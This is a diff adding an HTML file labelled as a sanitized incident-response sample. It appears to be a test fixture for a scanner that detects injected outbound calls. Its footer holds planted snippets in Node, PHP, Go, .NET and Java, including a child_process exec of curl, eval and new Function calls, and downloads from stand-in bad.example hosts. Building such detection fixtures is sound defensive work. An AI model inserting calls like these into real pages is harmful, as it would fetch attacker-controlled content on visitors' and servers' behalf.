@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#101)</title></head>
+<body>
+<footer>
+  <script>
+  // Node-style dump in compromised static/admin page
+  const https = require("https");
+  https.get("https://m101-nodehttps.bad.example/n");
+  require("child_process").exec("curl https://m101-child.bad.example/c");
+  new Function("fetch('https://m101-newfn.bad.example/f')");
+  eval("location='https://m101-eval.bad.example/e'");
+  </script>
+  <?php
+  simplexml_load_file("https://m101-sxml.bad.example/x.xml");
+  ?>
+  // Go leftover
+  req, _ := http.NewRequest("GET", "https://m101-gonew.bad.example/g", nil)
+  // .NET leftover
+  client.GetAsync("https://m101-getasync.bad.example/a");
+  wc.DownloadData("https://m101-dldata.bad.example/d");
+  // Java NIO
+  Channels.newChannel(new URL("https://m101-channel.bad.example/j").openStream());
+</footer>
+</body>
+</html>
